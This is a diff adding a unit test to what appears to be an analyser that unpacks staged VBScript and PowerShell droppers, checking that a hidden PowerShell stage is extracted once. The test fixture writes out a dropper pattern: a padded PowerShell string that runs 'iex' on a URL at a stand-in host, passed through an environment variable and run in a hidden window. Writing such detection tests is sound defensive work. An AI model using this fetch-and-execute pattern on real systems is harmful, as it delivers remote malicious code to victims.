@@ -88,6 +88,17 @@ def test_process_environment_is_inherited_by_the_command():
     assert (it.g.vars["v"], it.g.vars["w"]) == ("hola", "hola")
 
 
+def test_what_an_executed_line_launches_comes_out():
+    """``Execute "sh.Run(cmd, 0)"``: that line says nothing on its own, so what it runs is a stage of the script."""
+    ps = "$u = 'http://descargas.example/a.ps1'; " + "; ".join(f"$n{i} = {i} + 187" for i in range(40)) + "; iex $u"
+    head = 'Set sh = CreateObject("WScript.Shell")\nsh.Environment("Process")("F0187") = "' + ps + '"\n'
+    _, s = _vbs(head + 'c = "cmd /c echo %F0187% | powershell -"\nExecute "r = sh.Run(c, 0)"\n')
+    assert [x["text"] for x in s.decoded_stages() if x.get("ext") == ".ps1"] == [ps]
+    # code that holds what it runs is analysed on its own: not twice
+    _, s = _vbs('Execute "Set sh = CreateObject(""WScript.Shell""): sh.Run ""powershell -Command Write-Host factura 0187 y mas"", 0"\n')
+    assert len(s.decoded_stages()) == 1
+
+
 def test_echo_into_something_else_is_not_a_powershell_stage():
     _, s = _vbs('CreateObject("WScript.Shell").Run "cmd /c echo una linea cualquiera | findstr linea"\n')
     assert not [x for x in s.stages if x.ext == ".ps1"]
